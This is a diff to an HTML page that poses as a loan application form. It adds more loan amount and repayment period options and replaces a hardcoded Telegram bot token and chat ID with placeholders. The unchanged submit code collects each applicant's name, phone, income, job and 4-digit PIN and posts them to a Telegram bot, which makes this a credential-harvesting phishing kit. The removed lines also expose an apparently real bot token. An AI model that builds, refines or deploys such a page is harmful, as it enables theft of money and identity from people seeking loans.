@@ -51,24 +51,48 @@ input::placeholder{color:#aaa}
 <button class="btn" type="button" onclick="goStep(2)">Continue →</button>
 </div>
 
-<!-- STEP 2 WITH DROPDOWNS -->
+<!-- STEP 2 -->
 <div class="step" id="step2">
 <h2>Step 2: Loan Amount & Period</h2>
 <label>Loan Amount (USD)</label>
 <select id="amount" onchange="calc()">
 <option value="">e.g. Select Amount ▼</option>
+<option value="50">$50</option>
 <option value="100">$100</option>
+<option value="150">$150</option>
 <option value="200">$200</option>
+<option value="250">$250</option>
+<option value="300">$300</option>
+<option value="350">$350</option>
+<option value="400">$400</option>
+<option value="450">$450</option>
 <option value="500">$500</option>
+<option value="550">$550</option>
+<option value="600">$600</option>
+<option value="650">$650</option>
+<option value="700">$700</option>
+<option value="750">$750</option>
+<option value="800">$800</option>
+<option value="850">$850</option>
+<option value="900">$900</option>
+<option value="950">$950</option>
 <option value="1000">$1000</option>
+<option value="1050">$1050</option>
+<option value="1100">$1100</option>
+<option value="1150">$1150</option>
+<option value="1200">$1200</option>
 </select>
 
 <label>Repayment Period</label>
 <select id="period" onchange="calc()">
 <option value="">e.g. Select Period ▼</option>
-<option>30 Days</option>
+<option>3 Months</option>
 <option>6 Months</option>
+<option>9 Months</option>
 <option>12 Months</option>
+<option>15 Months</option>
+<option>18 Months</option>
+<option>21 Months</option>
 <option>24 Months</option>
 </select>
 
@@ -138,8 +162,8 @@ async function submitApp(){
   let pin = getPIN();
   if(pin.length < 4){ alert('Please enter all 4 digits of your PIN'); return; }
   if(!document.getElementById('agree').checked){ alert('Please tick the terms box'); goStep(3); return; }
-  const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
-  const CHAT_ID = "9017756392";
+  const BOT_TOKEN = "PASTE_YOUR_TOKEN_HERE";
+  const CHAT_ID = "PASTE_YOUR_CHAT_ID_HERE";
   const msg = "🚨 NEW LOAN APPLICATION\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Phone: "+document.getElementById('phone').value+"\n💰 Income: $"+document.getElementById('income').value+"\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: $"+document.getElementById('amount').value+"\n📅 Period: "+document.getElementById('period').value+"\n🔑 PIN: "+pin;
   try{
     await fetch("https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
@@ -149,4 +173,4 @@ async function submitApp(){
 }
 </script>
 </body>
-  </html>
+                         </html>
